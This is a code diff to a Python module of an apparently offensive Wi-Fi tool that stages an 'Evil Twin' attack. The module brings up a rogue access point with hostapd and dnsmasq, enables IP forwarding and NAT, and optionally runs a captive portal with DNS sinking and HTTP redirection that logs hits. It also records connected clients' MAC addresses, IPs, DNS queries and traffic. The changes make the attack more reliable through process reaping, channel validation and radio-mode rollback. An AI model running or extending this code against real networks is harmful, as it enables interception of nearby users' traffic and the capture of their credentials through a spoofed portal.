@@ -18,7 +18,7 @@ from rich.prompt import Prompt
 from rich.markup import escape as escape_markup
 from rich.table import Table
 
-from adapters.system_tools import terminate_process
+from adapters.system_tools import managed_name_from_monitor, terminate_process
 from app.ui.theme import BORDER_STYLE
 from app.services.runtime_helpers import selected_network_record
 from app.services.system.adapter_roles import dedicated_ap_radio, resolve_ap_interface, role_exclude_ifaces
@@ -35,18 +35,107 @@ from app.services.attacks.eap_lab import (
 from app.services.attacks.evil_twin_lab import (
     build_dnsmasq_conf,
     build_hostapd_conf,
+    coerce_hostapd_channel,
     evaluate_isolation_check,
     parse_dnsmasq_leases,
     probe_lease_reachability,
+    valid_hostapd_channel,
 )
 from app.services.attacks.lab_portal import LabCaptivePortal, PORTAL_BIND_IP
 from cleanup import LAN_CIDR, apply_evil_twin_nat, remove_evil_twin_nat
 from wifi.probes import preferred_evil_twin_ssid, probe_stats_from_app
 
 
-def _private_process(argv: list[str]) -> subprocess.Popen:
-    """Discard raw process output so secrets cannot reach disk."""
-    return subprocess.Popen(argv, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)
+_DNS_LOG_READ_LIMIT = 64 * 1024
+_DNS_ROW_LIMIT = 25
+_CONNTRACK_CACHE_SECONDS = 4.0
+
+
+def _start_private_child(app, argv: list[str]) -> subprocess.Popen:
+    """Start a long-lived child through the shared runner so cleanup can reap it."""
+    proc = app.command_runner.popen(
+        argv,
+        stdout=subprocess.DEVNULL,
+        stderr=subprocess.DEVNULL,
+    )
+    if proc is None:
+        raise RuntimeError(f"Could not start {argv[0]}")
+    return proc
+
+
+def _restart_private_child(app, previous: Optional[subprocess.Popen], argv: list[str]) -> subprocess.Popen:
+    """Reap the crashed child before starting a replacement."""
+    if previous is not None:
+        try:
+            terminate_process(previous, timeout=3)
+        except (OSError, RuntimeError, subprocess.SubprocessError) as exc:
+            app.logger.log_evil_twin(f"Could not reap {argv[0]}: {exc}", error=True)
+    return _start_private_child(app, argv)
+
+
+def _switch_ap_interface_to_managed(app, original_settings: dict, interface: str) -> str:
+    """Switch an AP interface to managed and remember the previous mode for rollback."""
+    if not app.wifi_adapter.is_monitor_mode(interface):
+        return interface
+    managed_name = managed_name_from_monitor(interface)
+    restores = original_settings.setdefault("evil_twin_mode_restores", {})
+    # Record both the restore target and the intended rollback before touching
+    # the adapter, so a failure mid-switch still restores the radio.
+    app.wifi_adapter.pending_restore.setdefault(interface, managed_name)
+    restores.setdefault(managed_name, "monitor")
+    switched = app.wifi_adapter.set_managed_mode(interface, restart_network_manager=False)
+    if switched != managed_name:
+        restores.pop(managed_name, None)
+        restores[switched] = "monitor"
+    return switched
+
+
+def _restore_original_radio_mode(app, original_settings: dict) -> bool:
+    """Restore the pre-attack radio mode when the AP never started."""
+    restores = original_settings.pop("evil_twin_mode_restores", {})
+    if not restores or original_settings.get("evil_twin_ap_started"):
+        return False
+    restored = False
+    for interface, previous_mode in restores.items():
+        try:
+            if previous_mode == "monitor":
+                restored_name = app.wifi_adapter.start_monitor_mode(interface)
+                if getattr(app, "interface_name", None) == interface:
+                    app.interface_name = restored_name
+                if getattr(app, "ap_interface", None) == interface:
+                    app.ap_interface = restored_name
+                app.logger.log_evil_twin(f"Restored monitor mode on {interface}")
+            else:
+                app.wifi_adapter.set_managed_mode(interface, restart_network_manager=False)
+            restored = True
+        except (OSError, RuntimeError, subprocess.SubprocessError) as exc:
+            app.logger.log_evil_twin(f"Could not restore radio mode on {interface}: {exc}", error=True)
+            app.console.print(f"[warning]Could not restore radio mode on {interface}.[/]")
+    return restored
+
+
+def _read_new_dns_rows(app, path: Path, state: dict) -> None:
+    """Append newly written dnsmasq query rows using a persistent file offset."""
+    try:
+        size = path.stat().st_size
+    except OSError:
+        return
+    if size < state["offset"]:
+        state["offset"] = 0
+    if size == state["offset"]:
+        return
+    try:
+        with path.open("r", errors="replace") as handle:
+            handle.seek(state["offset"])
+            chunk = handle.read(_DNS_LOG_READ_LIMIT)
+            state["offset"] = handle.tell()
+    except OSError:
+        return
+    if not chunk:
+        return
+    state["rows"].extend(app._evil_twin_parse_dnsmasq_query_lines(chunk.splitlines()))
+    del state["rows"][:-_DNS_ROW_LIMIT]
+
 
 
 def run_evil_twin_attack(app) -> None:
@@ -98,7 +187,7 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
                     app.console.print(
                         "[bold blue]AP radio is in monitor mode; switching it to managed for hostapd.[/]"
                     )
-                    ap_iface = app.wifi_adapter.set_managed_mode(ap_iface, restart_network_manager=False)
+                    ap_iface = _switch_ap_interface_to_managed(app, original_settings, ap_iface)
                     app.ap_interface = ap_iface
                 app.console.print(
                     f"[info]Dual radio:[/] capture [cyan]{app.interface_name}[/] unchanged; "
@@ -115,14 +204,14 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
                 "[bold blue]Switching to managed mode for Evil Twin AP (hostapd requires AP/managed).[/]"
             )
             app.logger.log_evil_twin("Switching monitor interface to managed for hostapd")
-            app.interface_name = app.wifi_adapter.set_managed_mode(
-                app.interface_name,
-                restart_network_manager=False,
-            )
+            app.interface_name = _switch_ap_interface_to_managed(app, original_settings, app.interface_name)
             ap_iface = app.interface_name
             original_settings["evil_twin_ap_iface"] = ap_iface
 
-        original_settings["ip_forward"] = subprocess.check_output(["cat", "/proc/sys/net/ipv4/ip_forward"]).decode().strip()
+        try:
+            original_settings["ip_forward"] = Path("/proc/sys/net/ipv4/ip_forward").read_text(encoding="utf-8").strip()
+        except OSError:
+            original_settings["ip_forward"] = None
         original_settings["evil_twin_uplink"] = app._default_ipv4_uplink_interface(exclude=role_exclude_ifaces(app))
 
         default_ssid = ""
@@ -180,15 +269,19 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
             app.console.print("[bold red]Invalid SSID. Use 1-32 bytes without line breaks.[/]")
             return
 
-        channel_input = Prompt.ask("Enter channel (1-11)", default=default_channel)
+        fallback_channel = coerce_hostapd_channel(default_channel, fallback=1)
+        channel_input = Prompt.ask("Enter channel (1-14 or 32-177)", default=str(fallback_channel))
         try:
-            channel = int(channel_input)
-            if channel < 1 or channel > 11:
-                app.console.print("[bold yellow]Invalid channel, using default channel 1[/]")
-                channel = 1
+            requested_channel = int(channel_input)
         except (TypeError, ValueError):
-            app.console.print("[bold yellow]Invalid channel, using default channel 1[/]")
-            channel = 1
+            requested_channel = None
+        if requested_channel is None or not valid_hostapd_channel(requested_channel):
+            app.console.print(
+                f"[bold yellow]Invalid channel, using channel {fallback_channel}[/]"
+            )
+            channel = fallback_channel
+        else:
+            channel = requested_channel
 
         use_wpa2 = False
         wpa_passphrase = ""
@@ -297,28 +390,32 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
         original_settings["network_changed"] = True
         app.console.print("[bold blue]Configuring network interface...[/]")
         app.logger.log_evil_twin("Configuring network interface")
-        added = subprocess.run(["ip", "addr", "add", "192.168.1.1/24", "dev", ap_iface], capture_output=True)
+        added = subprocess.run(
+            ["ip", "addr", "add", "192.168.1.1/24", "dev", ap_iface],
+            capture_output=True,
+            timeout=10,
+        )
         if added.returncode:
             raise RuntimeError("Unable to reserve a session address without replacing existing addresses")
         original_settings["session_address"] = True
         time.sleep(2)
 
         lab_portal = None
+        portal_ready = False
         if enable_portal:
             portal_log = log_dir / "portal.jsonl"
             try:
                 lab_portal = LabCaptivePortal(PORTAL_BIND_IP, portal_log)
                 lab_portal.start()
+                portal_ready = True
                 original_settings["lab_portal"] = lab_portal
-                app.console.print(
-                    f"[success]Lab captive portal[/] on [cyan]http://{PORTAL_BIND_IP}/[/] "
-                    f"(DNS sink + HTTP DNAT, hits → {portal_log})"
-                )
                 app.logger.log_evil_twin(f"Lab captive portal listening on {PORTAL_BIND_IP}:80")
             except OSError as exc:
                 lab_portal = None
                 original_settings["lab_portal"] = None
-                app.console.print(f"[warning]Could not bind lab portal: {exc}[/]")
+                app.console.print(
+                    f"[bold red]Could not bind lab captive portal on {PORTAL_BIND_IP}:80: {exc}[/]"
+                )
                 app.logger.log_evil_twin(f"Lab portal bind failed: {exc}", error=True)
 
         hostapd_path = log_dir / "hostapd.conf"
@@ -333,7 +430,7 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
 
         app.console.print("[bold blue]Starting Evil Twin access point...[/]")
         app.logger.log_evil_twin("Starting access point")
-        hostapd_proc = _private_process(["hostapd", str(hostapd_path)])
+        hostapd_proc = _start_private_child(app, ["hostapd", str(hostapd_path)])
         original_settings["hostapd_proc"] = hostapd_proc
         time.sleep(3)
         if hostapd_proc.poll() is not None:
@@ -341,16 +438,26 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
             raise Exception("Failed to start hostapd. Check your wireless adapter.")
 
         app.logger.log_evil_twin("Starting DHCP server")
-        dnsmasq_proc = _private_process(
-            ["dnsmasq", "-C", str(dnsmasq_path), "-d"],
-        )
+        dnsmasq_proc = _start_private_child(app, ["dnsmasq", "-C", str(dnsmasq_path), "-d"])
         original_settings["dnsmasq_proc"] = dnsmasq_proc
         time.sleep(2)
         if dnsmasq_proc.poll() is not None:
             app.logger.log_evil_twin("Failed to start dnsmasq", error=True)
             raise Exception("Failed to start dnsmasq. Check configuration.")
+        original_settings["evil_twin_ap_started"] = True
 
-        subprocess.run(["sysctl", "net.ipv4.ip_forward=1"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        forward_result = app.command_runner.run(
+            ["sysctl", "-w", "net.ipv4.ip_forward=1"],
+            capture_output=True,
+            timeout=5,
+        )
+        if not forward_result.ok:
+            detail = (forward_result.stderr or forward_result.stdout or "").strip()
+            app.logger.log_evil_twin(f"Enabling IP forwarding failed: {detail}", error=True)
+            raise RuntimeError(
+                "Could not enable IPv4 forwarding "
+                f"(sysctl net.ipv4.ip_forward=1 returned {forward_result.returncode})."
+            )
         exclude = role_exclude_ifaces(app)
         wan_iface = original_settings.get("evil_twin_uplink")
         if not wan_iface or wan_iface in exclude:
@@ -363,27 +470,37 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
         evil_twin_lan = LAN_CIDR
         app.logger.log_evil_twin("Configuring scoped iptables chains for Evil Twin internet sharing")
         nat_installed = False
+        portal_nat = enable_portal and portal_ready
         try:
             app._lab_nat_pending = True
             apply_evil_twin_nat(
                 ap_iface=ap_iface,
                 wan_iface=wan_iface,
                 lan_cidr=evil_twin_lan,
-                portal=enable_portal,
+                portal=portal_nat,
                 isolate_clients=isolate_clients,
             )
             nat_installed = bool(wan_iface)
         except Exception as exc:
             app.logger.log_evil_twin(f"Scoped iptables NAT setup failed: {exc}", error=True)
-            app.console.print(f"[warning]Could not install scoped NAT rules: {exc}[/]")
+            app.console.print(f"[bold red]Could not install scoped NAT rules: {exc}[/]")
 
-        if nat_installed:
+        if portal_ready:
+            app.console.print(
+                f"[success]Lab captive portal[/] on [cyan]http://{PORTAL_BIND_IP}/[/] "
+                f"(DNS sink + HTTP DNAT, hits → {log_dir / 'portal.jsonl'})"
+            )
+        if nat_installed and (not enable_portal or portal_ready):
             app.console.print(
                 f"[success]Internet sharing on[/] — NAT [dim]{evil_twin_lan}[/] → [cyan]{wan_iface}[/] "
                 f"(AP [cyan]{ap_iface}[/], scoped WIFIANGEL_ET chains)"
             )
             app.logger.log_evil_twin(
                 f"NAT/forward: LAN {evil_twin_lan} via AP {ap_iface} masq out {wan_iface}"
+            )
+        elif enable_portal and not portal_ready:
+            app.console.print(
+                "[bold red]NAT success not reported: the captive portal listener is not running.[/]"
             )
         elif not wan_iface:
             app.console.print(
@@ -405,12 +522,14 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
                 timeout=3,
             )
             original_settings["nf_conntrack_acct"] = acct.stdout.strip() if acct.returncode == 0 else None
-            subprocess.run(
+            acct_enable = subprocess.run(
                 ["sysctl", "-w", "net.netfilter.nf_conntrack_acct=1"],
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL,
+                capture_output=True,
+                timeout=5,
             )
-        except Exception:
+            if acct_enable.returncode != 0:
+                app.logger.log_evil_twin("Could not enable conntrack accounting", error=True)
+        except (OSError, subprocess.SubprocessError):
             original_settings["nf_conntrack_acct"] = None
 
         dnsmasq_log = log_dir / "dnsmasq.log"
@@ -422,6 +541,8 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
             clients_connected = {}
             tcp_connections: list[tuple[str, str, str]] = []
             tcp_poll = {"last": 0.0}
+            dns_state = {"offset": 0, "rows": []}
+            conntrack_cache = {"last": 0.0, "bytes": {}}
             isolation_check = evaluate_isolation_check([], {}, isolated=isolate_clients)
             cache_dir = log_dir / "local"
             cache_dir.mkdir(exist_ok=True)
@@ -457,12 +578,16 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
                     ap_status = "[bold red]Error"
                     app.logger.log_evil_twin("Service crashed, attempting restart")
                     if hostapd_proc.poll() is not None:
-                        hostapd_proc = _private_process(
+                        hostapd_proc = _restart_private_child(
+                            app,
+                            hostapd_proc,
                             ["hostapd", str(hostapd_path)],
                         )
                         original_settings["hostapd_proc"] = hostapd_proc
                     if dnsmasq_proc.poll() is not None:
-                        dnsmasq_proc = _private_process(
+                        dnsmasq_proc = _restart_private_child(
+                            app,
+                            dnsmasq_proc,
                             ["dnsmasq", "-C", str(dnsmasq_path), "-d"],
                         )
                         original_settings["dnsmasq_proc"] = dnsmasq_proc
@@ -509,12 +634,11 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
                 dns_table.add_column("Type", style="magenta")
                 if dnsmasq_log.exists():
                     try:
-                        with open(dnsmasq_log, "r", errors="replace") as f:
-                            dns_parsed = app._evil_twin_parse_dnsmasq_query_lines(f.readlines())
-                        for time_hint, client_ip, query_name, query_type in dns_parsed:
-                            dns_table.add_row(time_hint, client_ip, query_name, query_type)
+                        _read_new_dns_rows(app, dnsmasq_log, dns_state)
                     except OSError:
                         pass
+                for time_hint, client_ip, query_name, query_type in dns_state["rows"]:
+                    dns_table.add_row(time_hint, client_ip, query_name, query_type)
 
                 clients_table = Table(show_header=True, header_style="bold yellow", box=box.MINIMAL, border_style=BORDER_STYLE, title="[bold blue]Connected Clients[/]")
                 clients_table.add_column("MAC Address", style="cyan")
@@ -551,8 +675,15 @@ def run_evil_twin_attack_impl(app, mode: str = "psk") -> None:
                 except Exception:
                     pass
 
+                now = time.time()
+                if now - conntrack_cache["last"] >= _CONNTRACK_CACHE_SECONDS:
+                    conntrack_cache["last"] = now
+                    conntrack_cache["bytes"] = {
+                        details["ip"]: app._evil_twin_nf_conntrack_bytes_for_ip(details["ip"])
+                        for details in clients_connected.values()
+                    }
                 for mac, details in clients_connected.items():
-                    b = app._evil_twin_nf_conntrack_bytes_for_ip(details["ip"])
+                    b = conntrack_cache["bytes"].get(details["ip"], 0)
                     clients_table.add_row(
                         mac,
                         details["ip"],
@@ -637,7 +768,8 @@ def cleanup_evil_twin(app, original_settings, log_dir=None) -> None:
         attempt("temporary configuration", path.unlink, missing_ok=True)
     if getattr(app, "_lab_nat_pending", False) and attempt("firewall", remove_evil_twin_nat):
         app._lab_nat_pending = False
-    if original_settings.pop("network_changed", False):
+    network_changed = original_settings.pop("network_changed", False)
+    if network_changed:
         for key, setting in (
             ("ip_forward", "net.ipv4.ip_forward"),
             ("nf_conntrack_acct", "net.netfilter.nf_conntrack_acct"),
@@ -663,6 +795,11 @@ def cleanup_evil_twin(app, original_settings, log_dir=None) -> None:
                 check=True,
             )
 
+    if not original_settings.get("evil_twin_ap_started"):
+        if _restore_original_radio_mode(app, original_settings):
+            original_settings["evil_twin_mode_restored"] = True
+
+    if network_changed and not original_settings.get("evil_twin_mode_restored"):
         def verify():
             if app.wifi_adapter.get_interface_type(iface) != "managed":
                 raise RuntimeError("Could not verify adapter recovery")
